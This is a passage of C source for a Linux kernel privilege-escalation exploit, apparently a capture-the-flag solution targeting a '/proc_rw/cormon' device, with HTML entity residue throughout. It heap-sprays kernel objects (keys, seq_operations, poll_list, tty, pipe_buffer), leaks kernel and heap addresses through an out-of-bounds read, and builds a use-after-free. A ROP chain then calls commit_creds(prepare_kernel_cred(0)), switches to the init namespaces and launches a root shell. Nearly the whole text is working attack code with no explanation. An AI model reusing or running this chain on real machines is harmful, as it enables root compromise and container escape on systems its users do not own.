+#define VMMAP_MASK 0xffffe00000000000
+
+#define N_STACK_PPS 240
+#define POLL_LIST_SIZE 16
+#define POLLFD_SIZE 8;
+#define PAGE_SIZE 4096
+#define SINGLE_START 0xffffffff812d0e30
+#define PROC_SINGLE_SHOW 0xffffffff81323390
+#define PREPARE_KERNEL_CRED 0xffffffff810e8e70
+#define COMMIT_CREDS 0xffffffff810e8bf0
+#define PUSH_RSI_JMP_RSI_39 0xffffffff815986b6
+#define POP_RSP_RET 0xffffffff81000755
+#define ADD_RSP_50_RET 0xffffffff8115c0a1
+#define POP_RDI_RET 0xffffffff81001cb9
+#define POP_RSI_RET 0xffffffff810033a5
+#define MOV_RDI_RAX_RET 0xffffffff81029a73
+#define SWAPGS_RESTORE_AND_RETURN_TO_USERMDOE 0xffffffff81c00f06
+#define FIND_TASK_BY_VPID 0xffffffff810e20f0
+#define INIT_NSPROXY 0xffffffff8245a760
+#define INIT_FS 0xffffffff82589780
+#define SWITCH_TASK_NAMESPACES 0xffffffff810e7300
+#define COPY_FS_STRUCT 0xffffffff812e45f0
+#define MOV_RCX_RAX 0xffffffff814e97e4
+#define ADD_RAX_R8 0xffffffff81565011
+#define POP_R8 0xffffffff811e23b1
+#define MOV_RAX_RCX 0xffffffff81039dda
+#define POP_RCX_RET 0xffffffff8101f89c
+#define PUSH_RCX_POP_RBX 0xffffffff8142c457
+#define MOV_RAX_RBX_POP_4 0xffffffff817a6b69
+#define PRINT_ADDR(str, x) printf("\033[0m\033[1;34m[+]%s \033[0m:0x%lx\n", str, x)
+void info_log(char* str){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[0m\033[1;32m[+]%s\033[0m\n",str);
+}
+
+void error_log(char* str){
+&nbsp;&nbsp;printf("\033[0m\033[1;31m[x]%s\033[0m\n",str);
+&nbsp;&nbsp;exit(1);
+}
+
+size_t user_cs, user_ss,user_rflags,user_sp;
+
+//int fd = 0;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// file pointer of process 'core'
+
+void saveStatus(){
+&nbsp;&nbsp;__asm__("mov user_cs, cs;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "mov user_ss, ss;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "mov user_sp, rsp;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "pushf;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "pop user_rflags;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; );
+&nbsp;&nbsp;puts("\033[34m\033[1m[+]Status has been saved . \033[0m");
+}
+
+void get_root(){
+&nbsp; &nbsp; if(!getuid()){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;info_log("Congratulation! We Win!!!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;system("/bin/bash");
+&nbsp; &nbsp; }
+&nbsp; &nbsp; error_log("get root failed!");
+}
+
+void debug(){
+&nbsp; &nbsp; info_log("Debugging here!");
+&nbsp; &nbsp; getchar();
+}
+
+pthread_mutex_t mutex = PTHREAD_MUTEX_INITIALIZER;
+pthread_t poll_tid[0x1000];
+int fds[0x100];&nbsp;&nbsp;//monitor target fd
+int poll_threads;
+size_t kernel_offset;
+size_t kernel_base;
+size_t page_offset_base;
+int key_id[0x1000];
+int seq_id[SEQ_SPRAY_NR + 128];
+int ptmx_id[TTY_SPRAY_NR];
+int pipe_id[0x400][2];
+
+struct poll_args{
+&nbsp; &nbsp; int t_id;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//thread_id
+&nbsp; &nbsp; int size;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//the size you want to allocated
+&nbsp; &nbsp; int timeout;
+&nbsp; &nbsp; int hang;
+};
+
+/* to run the exp on the specific core only */
+void bind_core(int core)
+{
+&nbsp; &nbsp; cpu_set_t cpu_set;
+&nbsp; &nbsp; CPU_ZERO(&cpu_set);
+&nbsp; &nbsp; CPU_SET(core, &cpu_set);
+&nbsp; &nbsp; if(sched_setaffinity(getpid(), sizeof(cpu_set), &cpu_set) &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("bind core failed..");
+&nbsp; &nbsp; }
+}
+
+void bind_thread_core(int core){
+&nbsp; &nbsp; cpu_set_t cpu_set;
+&nbsp; &nbsp; CPU_ZERO(&cpu_set);
+&nbsp; &nbsp; CPU_SET(core, &cpu_set);
+&nbsp; &nbsp; if(pthread_setaffinity_np(pthread_self(), sizeof(cpu_set), &cpu_set) &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("bind core failed...");
+&nbsp; &nbsp; }
+}
+
+void *alloc_poll_list(void *args){
+
+&nbsp; &nbsp; struct pollfd *pfds;
+&nbsp; &nbsp; int id, want_size, timeout, nfds, hang;
+&nbsp; &nbsp; id = ((struct poll_args *)args)-&gt;t_id;
+&nbsp; &nbsp; want_size = ((struct poll_args *)args)-&gt;size;
+&nbsp; &nbsp; timeout = ((struct poll_args *)args)-&gt;timeout;
+&nbsp; &nbsp; hang = ((struct poll_args *)args)-&gt;hang;
+
+&nbsp; &nbsp; /* nfds need modify :) */
+&nbsp; &nbsp; want_size = want_size - ((want_size/PAGE_SIZE)+1)*POLL_LIST_SIZE;
+&nbsp; &nbsp; nfds = (N_STACK_PPS + want_size)/POLLFD_SIZE;
+
+&nbsp; &nbsp; pfds = calloc(nfds, sizeof(struct pollfd));
+&nbsp; &nbsp; for(int i = 0; i &lt; nfds; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pfds[i].fd = fds[0];
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pfds[i].events = POLLERR;
+&nbsp; &nbsp; }
+&nbsp; &nbsp; bind_thread_core(0);
+&nbsp; &nbsp; pthread_mutex_lock(&mutex);
+&nbsp; &nbsp; poll_threads++;
+&nbsp; &nbsp; pthread_mutex_unlock(&mutex);
+&nbsp; &nbsp; poll(pfds, nfds, timeout);
+&nbsp; &nbsp; bind_thread_core(1);
+
+&nbsp; &nbsp; if(hang){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pthread_mutex_lock(&mutex);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;poll_threads--;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pthread_mutex_unlock(&mutex);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while(1){}
+&nbsp; &nbsp; }
+&nbsp; &nbsp; return NULL;
+}
+
+void create_poll_thread(int id, size_t size, int timeout, int hang){
+&nbsp; &nbsp; int judge;
+&nbsp; &nbsp; struct poll_args *args;
+&nbsp; &nbsp; if(id &lt; 0 || size &lt; 0 || timeout &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("[x]create_poll_thread: Wrong argument!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* Include the poll_list head */
+&nbsp; &nbsp; if(!(size%PAGE_SIZE == 0 || size%PAGE_SIZE &gt; 0x10)){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("[x]create_poll_thread: size you want have to be suitable!\n");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; args = calloc(1, sizeof(struct poll_args));
+&nbsp; &nbsp; if(args == NULL){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("Calloc faield!");
+&nbsp; &nbsp; }
+&nbsp; &nbsp; args-&gt;t_id = id;
+&nbsp; &nbsp; args-&gt;size = size;
+&nbsp; &nbsp; args-&gt;timeout = timeout;
+&nbsp; &nbsp; args-&gt;hang = hang;
+
+&nbsp; &nbsp; if(pthread_create(&poll_tid[id], NULL, alloc_poll_list, args) != 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;perror("pthread created failed");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);
+&nbsp; &nbsp; }
+}
+void join_poll_threads(){
+&nbsp; &nbsp; for(int i = 0; i &lt; poll_threads; i++ ){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pthread_join(poll_tid[i], NULL);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; poll_threads = 0;
+}
+
+/*
+ * User_key_payload 
+ *
+ * */
+int key_alloc(char* description, void* payload, size_t plen){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return syscall(__NR_add_key, "user", description, payload, plen, KEY_SPEC_PROCESS_KEYRING);
+}
+int key_update(int id, void* payload, size_t plen){
+&nbsp;&nbsp;return syscall(__NR_keyctl, KEYCTL_UPDATE, id, payload, plen, NULL);
+}
+int key_revoke(int id){
+&nbsp;&nbsp;return syscall(__NR_keyctl, KEYCTL_REVOKE, id, NULL, NULL, NULL);
+}
+int key_read(int id, void* payload, size_t plen){
+&nbsp;&nbsp;return syscall(__NR_keyctl, KEYCTL_READ, id, payload, plen, NULL);
+}
+int key_unlink(int id){&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;
+&nbsp;&nbsp;return syscall(__NR_keyctl, KEYCTL_UNLINK, id, KEY_SPEC_PROCESS_KEYRING, NULL, NULL);
+}
+
+/*
+ * seq_operations alloc
+ * */
+int alloc_seq_op(){
+&nbsp; &nbsp; return open("/proc/self/stat", O_RDONLY);
+}
+
+void init_fds(){
+&nbsp; &nbsp; fds[0] = open("/etc/passwd", O_RDONLY);
+&nbsp; &nbsp; if(fds[0] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("open /etc/passwd failed");
+&nbsp; &nbsp; }
+}
+
+int leak_kernel_addr(char *buff){
+&nbsp; &nbsp; int idx = 0; 
+&nbsp; &nbsp; while(1){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(((size_t *)buff)[idx] &gt;= PROC_SINGLE_SHOW ){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;kernel_offset = ((size_t *)buff)[idx] - PROC_SINGLE_SHOW;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;kernel_base = kernel_offset + 0xffffffff81000000;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return 1; 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;idx++;
+&nbsp; &nbsp; }
+&nbsp; &nbsp; return -1;
+}
+
+int leak_heap_addr(char *buff){
+&nbsp; &nbsp; int idx = 0; 
+&nbsp; &nbsp; size_t tmp_addr;
+&nbsp; &nbsp; while(1){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;tmp_addr = ((size_t *)buff)[idx];
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(((tmp_addr & HEAP_MASK) == HEAP_MASK)&&((tmp_addr & KERNEL_MASK) != KERNEL_MASK)&&((tmp_addr & VMMAP_MASK) != VMMAP_MASK)){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;page_offset_base = ((size_t *)buff)[idx];
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return 1; 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;idx++;
+&nbsp; &nbsp; }
+&nbsp; &nbsp; return -1;
+
+}
+
+int alloc_pipe_buffer(int i){
+&nbsp; &nbsp; if(pipe(pipe_id[i]) &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("Alloc pipe buffer failed");
+&nbsp; &nbsp; }
+&nbsp; &nbsp; if(write(pipe_id[i][1], "XXXXX", 5) &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("write to pipe buffer failed");
+&nbsp; &nbsp; }
+}
+
+void main(){
+&nbsp; &nbsp; char description[0x100] = {0};
+&nbsp; &nbsp; char data[0x1000] = {0};
+&nbsp; &nbsp; char buff[0x600] = {0};
+&nbsp; &nbsp; int proc_fd;
+&nbsp; &nbsp; int victim_key_idx = -1;
+&nbsp; &nbsp; size_t fake_ops;
+&nbsp; &nbsp; size_t *magic_rop;
+
+&nbsp; &nbsp; init_fds();
+&nbsp; &nbsp; proc_fd = open("/proc_rw/cormon", O_RDWR); 
+
+&nbsp; &nbsp; info_log("Step I: Bind the core_0 and Save Status");
+&nbsp; &nbsp; bind_core(0);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;
+&nbsp; &nbsp; saveStatus();
+
+&nbsp; &nbsp; info_log("Step II: Spraying the 0x20 seq_operations for cleaning the slab...");
+&nbsp; &nbsp; for(int i = 0; i &lt; SEQ_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;seq_id[i] = alloc_seq_op();
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(seq_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("Allocate the seq_operations failed");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; info_log("Step III: Spraying part of the 0x20 user_key_payload...");
+
+&nbsp; &nbsp; for(int i = 0; i &lt; 72; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;setxattr("/home/user/.bashrc", "user.x", data, 32, XATTR_CREATE);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sprintf(description, "payload_%d", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;memset(buff, i, sizeof(buff));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_id[i] = key_alloc(description, buff, 0x8);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(key_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[X]key index %d id is %d\n", i,key_id[i]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("key alloc failed!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; } 
+
+&nbsp; &nbsp; info_log("Step IV: Spraying the poll_list in type 4096+32...");
+&nbsp; &nbsp; bind_core(1);
+&nbsp; &nbsp; for(int i = 0; i &lt; 14; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;create_poll_thread(i, 4096+32, 3000, 0);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; bind_core(0);
+&nbsp; &nbsp; while(poll_threads != 14){};
+
+&nbsp; &nbsp; sleep(1);
+&nbsp; &nbsp; info_log("Step V: Spraying remain of the 0x20 user_key_payload...");
+&nbsp; &nbsp; for(int i = 72; i &lt; USER_KEY_PAYLOAD_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;setxattr("/home/user/.bashrc", "user.x", data, 32, XATTR_CREATE);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sprintf(description, "payload_%d", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;memset(buff, i, sizeof(buff));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_id[i] = key_alloc(description, buff, 0x8);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(key_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[X]key index %d id is %d\n", i,key_id[i]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("key alloc failed!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }&nbsp;&nbsp;
+
+&nbsp; &nbsp; info_log("Step VI: Insert the proc_rw/cormons's 4096 object and free random one user_key_payload..");
+&nbsp; &nbsp; write(proc_fd, data, 4096); 
+&nbsp; &nbsp; join_poll_threads();
+
+&nbsp; &nbsp; info_log("Step VII: Construct UAF by seq_operations...");
+&nbsp; &nbsp; for(int i = SEQ_SPRAY_NR; i &lt; SEQ_SPRAY_NR + 128; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;seq_id[i] = alloc_seq_op();
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(seq_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("Allocate the seq_operations failed");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; info_log("Step VIII: OOB read for leaking the kernel address...");
+&nbsp; &nbsp; for(int i = 0; i &lt; USER_KEY_PAYLOAD_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(key_read(key_id[i], data, 0x1000) &gt; 0x10){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;victim_key_idx = i;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+&nbsp; &nbsp; if(victim_key_idx == -1){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("Unfortunatly!We do not found the victim key..");
+&nbsp; &nbsp; }else{
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("The victim key idx we found is %d\n", victim_key_idx);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; if(leak_kernel_addr(data) &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("Leaking kernel base failed");
+&nbsp; &nbsp; }
+&nbsp; &nbsp; printf("[+]Congratualation!You find the kernel offset : 0x%lx\n", kernel_offset);
+&nbsp; &nbsp; puts("Free the user_key_payloads, except the corrupted user_key_payload");
+&nbsp; &nbsp; for(int i = 0; i &lt; USER_KEY_PAYLOAD_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(i == victim_key_idx) continue;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_revoke(key_id[i]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_unlink(key_id[i]);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; sleep(1);
+&nbsp; &nbsp; for(int i = 0; i &lt; TTY_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ptmx_id[i] = open("/dev/ptmx", O_RDWR | O_NOCTTY);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(ptmx_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("Alloc the ptmx failed...");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+&nbsp; &nbsp; if(key_read(key_id[victim_key_idx], data, 0x1000) &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("read victim key failed");
+&nbsp; &nbsp; }&nbsp; &nbsp; 
+&nbsp; &nbsp; if(leak_heap_addr(data) &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("leak heap base failed");
+&nbsp; &nbsp; }
+&nbsp; &nbsp; printf("[+]We found the kmalloc-1024 slab addr: 0x%lx\n", page_offset_base);
+&nbsp; &nbsp; info_log("Up to now, We found those address :)");
+&nbsp; &nbsp; PRINT_ADDR("Kernel base addr", kernel_base);
+&nbsp; &nbsp; PRINT_ADDR("Kernel offset", kernel_offset);
+&nbsp; &nbsp; PRINT_ADDR("Kernel 1024 kmalloc", page_offset_base);
+&nbsp; &nbsp; info_log("Step IX: Hijack the control stream...");
+&nbsp; &nbsp; puts("Free the part2 seq_operations...");
+&nbsp; &nbsp; for(int i = SEQ_SPRAY_NR; i &lt; SEQ_SPRAY_NR + 128; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;close(seq_id[i]);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; puts("Allocate 32 size poll_list...");
+&nbsp; &nbsp; /* these up will free twice the victim user_key_payload */
+&nbsp; &nbsp; bind_core(1);
+&nbsp; &nbsp; for(int i = 0; i &lt; 192; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;create_poll_thread(i, 32, 4000, 1);
+&nbsp; &nbsp; } 
+&nbsp; &nbsp; while(poll_threads != 192){};
+&nbsp; &nbsp; usleep(250000);
+&nbsp; &nbsp; bind_core(0);
+&nbsp; &nbsp; /* these up will alloc twice the victim user_key_payload */
+&nbsp; &nbsp; puts("Free victim user_key_payload to construct poll_list uaf...");
+&nbsp; &nbsp; key_revoke(key_id[victim_key_idx]);
+&nbsp; &nbsp; key_unlink(key_id[victim_key_idx]);
+&nbsp; &nbsp; ((size_t *)data)[0] = page_offset_base - 0x18;
+&nbsp; &nbsp; sleep(1); 
+&nbsp; &nbsp; puts("Allocate setxattr and user_key_payload...");
+&nbsp; &nbsp; for(int i = 0; i &lt; USER_KEY_PAYLOAD_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;setxattr("/home/user/.bashrc", "user.x", data, 32, XATTR_CREATE);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sprintf(description, "payload_%d", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;memset(buff, i, sizeof(buff));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_id[i] = key_alloc(description, buff, 0x8);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(key_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[X]key index %d id is %d\n", i,key_id[i]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("key alloc failed!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; } 
+&nbsp; &nbsp; puts("Free all the tty and alloc pipe_buffer...");
+&nbsp; &nbsp; for(int i = 0; i &lt; TTY_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;close(ptmx_id[i]);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; sleep(1);
+&nbsp; &nbsp; for(int i = 0; i &lt; 0x400; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;alloc_pipe_buffer(i);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; while(poll_threads != 0){};
+&nbsp; &nbsp; sleep(1);
+&nbsp; &nbsp; puts("[+]down!");
+&nbsp; &nbsp; info_log("Step X: Construct our magic ROP :^)");
+&nbsp; &nbsp; memset(data, 0x41, sizeof(data));
+&nbsp; &nbsp; fake_ops = page_offset_base + 0x18;&nbsp; &nbsp;
+&nbsp; &nbsp; *(size_t *)&(data[0]) = ADD_RSP_50_RET + kernel_offset;
+&nbsp; &nbsp; *(size_t *)&(data[0x10]) = fake_ops;
+&nbsp; &nbsp; *(size_t *)&(data[0x20]) = PUSH_RSI_JMP_RSI_39 + kernel_offset;
+&nbsp; &nbsp; *(size_t *)&(data[0x39]) = POP_RSP_RET + kernel_offset;
+
+&nbsp; &nbsp; /* ROP */
+&nbsp; &nbsp; size_t index = 0;
+&nbsp; &nbsp; magic_rop = (size_t *)&(data[0x58]);
+&nbsp; &nbsp; magic_rop[index++] = POP_RDI_RET + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = 0;
+&nbsp; &nbsp; magic_rop[index++] = PREPARE_KERNEL_CRED + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = MOV_RDI_RAX_RET + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = COMMIT_CREDS + kernel_offset;
+
+&nbsp; &nbsp; /* switch_task_namespaces(find_task_by_vpid(1), init_nsproxy) */
+&nbsp; &nbsp; magic_rop[index++] = POP_RDI_RET + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = 1;
+&nbsp; &nbsp; magic_rop[index++] = FIND_TASK_BY_VPID + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = POP_RCX_RET + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = 0x1000;
+&nbsp; &nbsp; magic_rop[index++] = MOV_RDI_RAX_RET + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = POP_RSI_RET + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = INIT_NSPROXY + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = SWITCH_TASK_NAMESPACES + kernel_offset;
+
+&nbsp; &nbsp; /* new_fs = copy_fs_struct(init_fs) */
+&nbsp; &nbsp; magic_rop[index++] = POP_RDI_RET + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = INIT_FS + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = COPY_FS_STRUCT + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = MOV_RCX_RAX + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = PUSH_RCX_POP_RBX + kernel_offset;
+
+&nbsp; &nbsp; /* find_task_by_vpid(getpid())-&gt;fs = new_fs */
+&nbsp; &nbsp; magic_rop[index++] = POP_RDI_RET + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = getpid();
+&nbsp; &nbsp; magic_rop[index++] = FIND_TASK_BY_VPID + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = POP_R8 + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = 0x6e0;
+&nbsp; &nbsp; magic_rop[index++] = ADD_RAX_R8 + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = MOV_RAX_RBX_POP_4 + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = 0xdeadbeef;
+&nbsp; &nbsp; magic_rop[index++] = 0xdeadbeef;
+&nbsp; &nbsp; magic_rop[index++] = 0xdeadbeef;
+&nbsp; &nbsp; magic_rop[index++] = 0xdeadbeef;
+
+&nbsp; &nbsp; magic_rop[index++] = SWAPGS_RESTORE_AND_RETURN_TO_USERMDOE + kernel_offset;
+&nbsp; &nbsp; magic_rop[index++] = 0xdeadbeef;
+&nbsp; &nbsp; magic_rop[index++] = 0xdeadbeef;
+&nbsp; &nbsp; magic_rop[index++] = (size_t)get_root;&nbsp; &nbsp;
+&nbsp; &nbsp; magic_rop[index++] = user_cs;&nbsp; &nbsp;
+&nbsp; &nbsp; magic_rop[index++] = user_rflags;&nbsp; &nbsp;
+&nbsp; &nbsp; magic_rop[index++] = user_sp + 8;&nbsp; &nbsp;
+&nbsp; &nbsp; magic_rop[index++] = user_ss;&nbsp; &nbsp;
+
+&nbsp; &nbsp; puts("[+]Done!");
+&nbsp; &nbsp; sleep(1);
+&nbsp; &nbsp; for(int i = 0; i &lt; 30; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sprintf(description, "payload_%d", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_id[i] = key_alloc(description, data, 0x200);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(key_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[X]key_%d alloc failed!", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("key_alloc failed");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+&nbsp; &nbsp; puts("Release the whole pipe_buffer...");
+&nbsp; &nbsp; for(int i = 0; i &lt; 0x400; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;close(pipe_id[i][1]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;close(pipe_id[i][0]);
+&nbsp; &nbsp; }
